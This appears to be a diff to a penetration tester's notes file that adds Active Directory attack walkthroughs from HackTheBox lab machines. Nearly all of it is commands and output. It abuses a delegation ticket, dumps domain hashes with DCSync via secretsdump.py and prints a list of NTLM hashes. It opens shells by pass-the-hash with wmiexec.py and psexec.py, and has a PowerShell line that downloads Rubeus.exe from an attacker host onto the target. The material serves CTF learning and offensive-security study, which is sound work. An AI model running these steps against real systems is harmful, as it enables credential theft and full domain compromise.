+SHdDCI8Gj7eeRyeL+JY/YOXnHEtDtBcOHOmRHl+pTSRp3gDJyvpv5a7jdZD/4NDnlXtLOTPogKl90NRqpl5TyZShaCT8zso1yOGShy9e62LPTIpGGdEn+0QkilTu6SnKMvFP8peypzXCSHdbigKxrXnCpOlih0cS3RFvOS0l/NWiu2rz1Jf9OK4eStuDaE2MhP+58kozQRyAhKCAVQw02V9g+r9jR+3xe96mKHG00ZPwLRgpRVfcHypgfWy9Hqr
+MtvO8tZpsbpd/+r32bGgce2aVtZp0rgq3NK1aD/ORE4V6AmynfgsQ+S4d53Dc76511AVtS1t11E6I1ilJVcMH+KnxGxOHi578pKSWHNPoUE5aQ58alCYIbljJcM/En16v+r+xM/rr8n9o483ma8b5KBuye5LZ1UB8IwlXSQSZbnB5y0cunIYgdfeBfBBB82ZWQcOx+kDyJIC/LkjBLxdpvPY8iqgk5GSn1KAQAu4lsFbgoRgT0BwhaueURGWNGy
+gRyNe7tPxUp3WJCTrItYEG+JHcERBorY17wvPZ24QcCEjf26k1PiedA0LplVSVzjW+c8dka3JZfsB0hC5HAJzairIt5yFIUy+iuFSNC3aRYUfxXrtGJYNmfwjHsWiUX3sFBUTnSmwZIqB9dgE175fto4C9EEjdOGtQBKHde9Y8foxEJaosVg6XTHNPpft5hmly0uQlEuVFIBOEbMaZ/NfJ7frBF/rMrdR8w2ZLp2+F6A/Akww+5TukENgPCszCL
+P7Y70VP4FXVK34r0JnEg4E8OoMs45iFN3eT9PU/kwNRCthxPx9xKvJd6cT9tzS8x9DbODLTbwhWrVIgTYXk6Fdlh/ogJXOd/DyF6ied0JEmy1znWnLwV2Vf+/ERnKEe0OJup3Pvsy8eNygMLBSMZ50K52Mr0oxplFP4rYXuR1hEoqgXJM++C+R7w4SUcNdtq7VcTpZkphV55YG6YugAaCOvrkwh66vgu0gQ39wrl23aWmli93cGdYC7+v4LzlXm
+qu5j15djwxPFo4H5MIH2oAMCAQCige4Eget9gegwgeWggeIwgd8wgdygKzApoAMCARKhIgQgaAtQsYwuKV21JRM2y619pvqa/Kam3r7S+Pi4vd6wVHChFBsSTElDT1JERUJFTExPVEEuSFRCohYwFKADAgEBoQ0wCxsJUElWT1RBUEkkowcDBQBgoQAApREYDzIwMjExMTA3MjExODE5WqYRGA8yMDIxMTEwODA3MTgxOVqnERgPMjAyMTExMTQ
+yMTE4MTlaqBQbEkxJQ09SREVCRUxMT1RBLkhUQqknMCWgAwIBAqEeMBwbBmtyYnRndBsSTElDT1JERUJFTExPVEEuSFRC
+
+```
+
+2. Save that base64-encoded ticket to a file, and decode it into a new file.
+```
+oxdf@parrot$ base64 -d machine.kirbi.b64 > machine.kirbi
+```
+3. Convert it to ccache format with another Impacket tool, ticketConverter.py
+```
+oxdf@parrot$ ticketConverter.py machine.kirbi machine.ccache
+Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
+
+[*] converting kirbi to ccache...
+[+] done
+```
+4. Set that file to be the KRB5CCNAME environment variable so that it is used to authentication on upcoming commands
+```
+oxdf@parrot$ export KRB5CCNAME=/home/oxdf/hackthebox/pivotapi-10.10.10.240/machine.ccache
+```
+5. Adjust Time Skew, update local system time to that of the server at the given IP.
+```
+oxdf@parrot$ sudo ntpdate -u 10.10.10.240
+```
+6. Dump Hashes using DcSync using secretsdump.py
+```
+oxdf@parrot$ secretsdump.py LICORDEBELLOTA.HTB/pivotapi\$@pivotapi.licordebellota.htb -dc-ip 10.10.10.240 -no-pass -k                                                          
+Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
+
+[-] Policy SPN target name validation might be restricting full DRSUAPI dump. Try -just-dc-user
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets                            
+Administrador:500:aad3b435b51404eeaad3b435b51404ee:efbb8ce4a3ea4cdd0377e13a6fe9e37e:::
+Invitado:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3fc8c66f79c15020a2c2c7f1cffd8049:::
+cybervaca:1000:aad3b435b51404eeaad3b435b51404ee:c33f387f6f7ab01aa1a8a29039d9feef:::
+LicorDeBellota.htb\3v4Si0N:1107:aad3b435b51404eeaad3b435b51404ee:bcc9e3e5704ae1c7a91cbef273ff23e5:::
+LicorDeBellota.htb\Kaorz:1109:aad3b435b51404eeaad3b435b51404ee:9c26ac73552428b4b624e7fbcc720b85:::
+LicorDeBellota.htb\jari:1116:aad3b435b51404eeaad3b435b51404ee:139fcd90ef171f43ef5b48025f773848:::
+LicorDeBellota.htb\superfume:1117:aad3b435b51404eeaad3b435b51404ee:cff95776a76ea23a8106d6653daa4cbc:::
+LicorDeBellota.htb\Dr.Zaiuss:1118:aad3b435b51404eeaad3b435b51404ee:cff95776a76ea23a8106d6653daa4cbc:::
+...[snip]...
+```
+7. Get Shell using wmiexec.py using Pass-The-Hash.
+```
+oxdf@parrot$ wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:c33f387f6f7ab01aa1a8a29039d9feef cybervaca@10.10.10.240
+Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
 
 [*] SMBv3.0 dialect used
 [!] Launching semi-interactive shell - Careful what you execute
 [!] Press help for extra shell commands
 C:\>whoami
-intelligence\administrator
-
-C:\>
+licordebellota\cybervaca
+C:\>cd \users\cybervaca\desktop
+C:\users\cybervaca\desktop>type root.txt
+b32c5e3e************************
 ```
+
+**Attack Scenario 2**
+
+[More](https://0xdf.gitlab.io/2023/05/06/htb-flight.html#get-ticket)
+
+We have a control over a service account (ie Microsoft Virtual Account) named `iis apppool\defaultapppool`
+
+
+[Rebeus.exe](https://github.com/Flangvik/SharpCollection/blob/master/NetFramework_4.0_Any/Rubeus.exe)
+
+```
+0. upload rebues.exe
+1. Use Rubeus.exe to first get a fake delegation ticket for the machine account.
+2. Save that base64-encoded ticket and save it as ticket.kirbi
+3. Convert it to ccache format with another Impacket tool, ticketConverter.py
+  - we can also use kirbi2ccache to convert
+4. Set that file to be the KRB5CCNAME environment variable so that it is used to authentication on upcoming commands
+5. Adjust Time Skew, update local system time to that of the server at the given IP.
+6. Dump Hashes using DcSync using secretsdump.py
+7. Get Shell using wmiexec.py or psexec.py using Pass-The-Hash.
+```
+```
+c:\ProgramData>powershell wget 10.10.14.6/Rubeus.exe -outfile rubeus.exe
+```
+```
+c:\ProgramData>.\rubeus.exe tgtdeleg /nowrap
+```
+```
+oxdf@hacky$ kirbi2ccache ticket.kirbi ticket.ccache 
+```
+```
+oxdf@hacky$ export KRB5CCNAME=ticket.ccache 
+```
+```
+oxdf@hacky$ sudo ntpdate -s flight.htb
+```
+```
+oxdf@hacky$ secretsdump.py -k -no-pass g0.flight.htb -just-dc-user administrator
+```
+```
+oxdf@hacky$ rlwrap -cAr psexec.py administrator@flight.htb -hashes aad3b435b51404eeaad3b435b51404ee:43bbfc530bab76141b12c8446e30c17c
+```
+
+
 # CREDENTIAL DUMPING
 
 [More](https://the-pentesting-guide.marmeus.com/situational_awareness/windows/dumping-credentials#local-security-authority-subsystem-service-lsass)
